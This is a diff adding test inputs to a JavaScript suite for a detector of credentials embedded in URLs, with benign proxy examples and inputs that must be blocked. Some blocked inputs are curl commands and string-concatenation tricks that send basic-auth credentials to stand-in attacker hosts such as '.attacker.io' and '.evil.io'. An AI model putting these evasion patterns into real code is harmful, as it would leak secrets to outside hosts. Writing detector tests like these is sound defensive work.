@@ -39,6 +39,14 @@ describe("creds.basic_auth_url on reserved example hosts (#4909)", () => {
     `- see ${url("http", "user:pass", "host:port")}\n  indented continuation`,
     `"${url("http", "u:hunter2", "svc.test")}" + "/api"`.split(" + ")[0],
     `["${url("http", "u:hunter2", "svc.test")}", "${url("http", "u:hunter2", "a.example")}"]`,
+    `HTTP_PROXY=${url("http", "user:s3cret", "proxy.example:8080")}\nNO_PROXY=localhost\n`,
+    `export HTTP_PROXY=${url("http", "user:s3cret", "proxy.example:8080")}\nexport NO_PROXY=localhost`,
+    `proxy: ${url("http", "user:s3cret", "proxy.example:8080")}\ntimeout: 5`,
+    `Use \`${url("http", "user:pass", "host:port")}\` for the proxy.`,
+    `The format is \`${url("http", "user:pass", "host:port")}\`.`,
+    `{"proxy": "${url("http", "u:hunter2", "svc.test")}"}`,
+    `PROXY = "${url("http", "u:hunter2", "svc.test")}"  # fake\nTIMEOUT = 5`,
+    `setProxy("${url("http", "u:hunter2", "svc.test")}");`,
   ];
   for (const input of benign) {
     test(`clean: ${input}`, () => {
@@ -102,6 +110,18 @@ describe("creds.basic_auth_url on reserved example hosts (#4909)", () => {
     `"${url("https", "deploy:Zx81Kq7vLm", "svc.test")}\t.evil.io"`,
     `"${url("https", "deploy:Zx81Kq7vLm", "svc.test")}\tevil.io"`,
     `\`${url("https", "deploy:Zx81Kq7vLm", "svc.test")}\n.evil.io\``,
+    `"${url("https", "deploy:Zx81Kq7vLm", "svc.test")}"/*c*/+rest`,
+    `"${url("https", "deploy:Zx81Kq7vLm", "svc.test")}" /* c */ + rest`,
+    `curl "${url("https", "u:Zx81Kq7vLm", "api.example.com")}".attacker.io/x`,
+    `curl '${url("https", "u:Zx81Kq7vLm", "api.example.com")}'.attacker.io/x`,
+    `curl "${url("https", "u:Zx81Kq7vLm", "api.example.com")}"$SUFFIX`,
+    `"${url("https", "deploy:Zx81Kq7vLm", "svc.test")}"".evil.io"`,
+    `URL = "${url("https", "deploy:Zx81Kq7vLm", "svc.test")}" \\\n    ".evil.io"`,
+    `"${url("https", "deploy:Zx81Kq7vLm", "api.example.com")}".replace("example.com", "acme.io")`,
+    `("${url("https", "deploy:Zx81Kq7vLm", "api.example.com")}").replace("example.com", "acme.io")`,
+    `URL = ("${url("https", "deploy:Zx81Kq7vLm", "svc.test")}"\n       ".evil.io")`,
+    `const u = "${url("https", "deploy:Zx81Kq7vLm", "svc.test")}"\n  + ".evil.io";`,
+    `const u = "${url("https", "deploy:Zx81Kq7vLm", "svc.test")}" // base\n  + ".evil.io";`,
   ];
   for (const input of controls) {
     test(`blocks: ${input}`, () => {
